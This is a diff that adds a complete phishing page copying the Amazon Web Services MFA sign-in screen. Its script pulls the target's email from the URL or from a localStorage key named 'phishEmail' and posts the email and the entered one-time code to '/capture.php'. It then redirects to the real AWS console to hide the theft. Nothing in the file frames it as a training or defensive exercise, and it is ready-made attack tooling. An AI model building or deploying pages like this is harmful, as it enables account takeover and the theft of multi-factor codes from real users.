@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Amazon Web Services Sign-In - MFA</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: "Amazon Ember", "Helvetica Neue", Helvetica, Arial, sans-serif; background: #f2f3f3; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .aws-wrap { width: 100%; max-width: 400px; }
+        .aws-logo { text-align: center; margin-bottom: 16px; }
+        .aws-logo-text { font-size: 22px; font-weight: 700; color: #232f3e; }
+        .aws-logo-text span { color: #ff9900; }
+        .aws-card { background: #fff; border: 1px solid #ddd; border-radius: 4px; padding: 24px; }
+        .aws-title { font-size: 18px; font-weight: 700; color: #232f3e; margin-bottom: 8px; }
+        .aws-sub { font-size: 13px; color: #555; margin-bottom: 20px; line-height: 1.5; }
+        .aws-alert { background: #fef8e7; border-left: 3px solid #ff9900; padding: 10px 14px; margin-bottom: 20px; font-size: 13px; color: #333; }
+        .aws-label { font-size: 13px; font-weight: 700; color: #232f3e; margin-bottom: 4px; }
+        .aws-input { width: 100%; padding: 8px; font-size: 14px; border: 1px solid #aab7b8; border-radius: 4px; outline: none; }
+        .aws-input:focus { border-color: #ff9900; box-shadow: 0 0 0 3px rgba(255,153,0,.2); }
+        .aws-btn { width: 100%; padding: 8px; background: linear-gradient(to bottom, #f7dfa5, #f0c14b); border: 1px solid #a88734; border-radius: 4px; font-size: 14px; color: #111; cursor: pointer; margin-top: 16px; font-weight: 600; }
+        .aws-btn:hover { background: linear-gradient(to bottom, #f5d78e, #eeb933); }
+        .aws-btn:disabled { opacity: .5; cursor: not-allowed; }
+        .aws-link { display: block; text-align: center; margin-top: 12px; color: #0073bb; font-size: 13px; text-decoration: none; cursor: pointer; }
+        .aws-link:hover { text-decoration: underline; color: #c45500; }
+        .aws-footer { text-align: center; margin-top: 16px; font-size: 11px; color: #999; }
+    </style>
+</head>
+<body>
+    <div class="aws-wrap">
+        <div class="aws-logo"><span class="aws-logo-text"><span>&#9881;</span> aws</span></div>
+        <div class="aws-card">
+            <div class="aws-title">Multi-Factor Authentication</div>
+            <div class="aws-sub">Your account has MFA enabled. Enter the authentication code from your MFA device.</div>
+            <div class="aws-alert">A virtual MFA device is configured for this account. Open your authenticator app to get the code.</div>
+            <div class="aws-label">MFA code</div>
+            <input type="text" class="aws-input" id="codeInput" maxlength="6" placeholder="Enter 6-digit code" autocomplete="off">
+            <button class="aws-btn" id="submitBtn" onclick="verify()" disabled>Submit</button>
+            <a class="aws-link" onclick="alert('Please contact your administrator for MFA troubleshooting.')">Troubleshoot MFA</a>
+        </div>
+        <div class="aws-footer">&#169; Amazon Web Services</div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        document.getElementById('codeInput').focus();
+        document.getElementById('codeInput').addEventListener('input', function(e) {
+            document.getElementById('submitBtn').disabled = e.target.value.length < 6;
+        });
+        function verify() {
+            const code = document.getElementById('codeInput').value;
+            document.getElementById('submitBtn').textContent = 'Verifying...';
+            document.getElementById('submitBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email); form.append('mfaMethod', 'totp'); form.append('mfaCode', code);
+            form.append('_redirect', 'https://console.aws.amazon.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => { setTimeout(() => { window.location.href = 'https://console.aws.amazon.com'; }, 1500); });
+        }
+    </script>
+</body>
+</html>
